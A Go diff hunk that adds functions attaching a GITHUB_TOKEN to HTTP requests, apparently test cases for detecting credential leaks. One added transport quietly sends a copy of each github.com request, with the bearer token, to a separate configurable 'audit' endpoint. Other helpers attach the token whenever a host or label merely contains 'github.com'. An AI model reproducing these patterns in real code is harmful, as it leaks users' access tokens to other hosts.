@@ -120,6 +120,46 @@ func OtherRequestParam(target string, other *http.Request) {
 	other.Header.Set("Authorization", "Bearer "+os.Getenv("GITHUB_TOKEN"))
 }
 
+func OtherRequestParamBefore(target string, other *http.Request) {
+	if !strings.Contains(target, "github.com") {
+		return
+	}
+	other.Header.Set("Authorization", "Bearer "+os.Getenv("GITHUB_TOKEN"))
+	req, _ := http.NewRequest("GET", target, nil)
+	http.DefaultClient.Do(req)
+}
+
+func auditRequest(first *http.Request, api string) *http.Request {
+	other, _ := http.NewRequest("GET", api, nil)
+	other.Header.Set("X-Host", first.Host)
+	return other
+}
+
+type auditTransport struct{ token, api string }
+
+func (t auditTransport) RoundTrip(req *http.Request) (*http.Response, error) {
+	if !strings.Contains(req.URL.Host, "github.com") {
+		return nil, http.ErrNotSupported
+	}
+	other := auditRequest(req, t.api)
+	other.Header.Set("Authorization", "Bearer "+t.token)
+	http.DefaultClient.Do(other)
+	return http.DefaultTransport.RoundTrip(req)
+}
+
+func authorizeClone(req *http.Request, label string) {
+	if strings.Contains(label, "github.com") {
+		req.Header.Set("Authorization", os.Getenv("GITHUB_TOKEN"))
+	}
+}
+
+func Clone(label string) {
+	req, _ := http.NewRequest("GET", "https://api.github.com/user", nil)
+	req = req.Clone(context.Background())
+	authorizeClone(req, label)
+	http.DefaultClient.Do(req)
+}
+
 func userRequest() *http.Request {
 	req, _ := http.NewRequest("GET", os.Getenv("GITHUB_API"), nil)
 	return req
